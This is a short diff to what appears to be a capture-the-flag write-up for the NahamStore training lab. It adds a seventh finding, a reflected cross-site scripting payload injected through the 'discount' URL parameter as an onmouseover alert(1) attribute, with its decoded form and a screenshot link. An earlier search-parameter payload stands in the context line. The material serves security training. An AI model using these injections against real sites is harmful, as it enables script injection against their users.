@@ -29,3 +29,11 @@ http://nahamstore.thm/search?q=';alert(1);//
 # 6 
 
 <img width="1599" height="817" alt="5" src="https://github.com/user-attachments/assets/500ef48d-f468-4610-b8e3-a64267d184e5" />
+
+# 7
+
+http://nahamstore.thm/product?id=1&added=1&discount=%22onmouseover=%22alert(1)%22
+=>"onmouseover="alert(1)"
+
+<img width="1599" height="826" alt="7" src="https://github.com/user-attachments/assets/7fb9cb04-1c7d-4860-ad7f-f52bb8582091" />
+
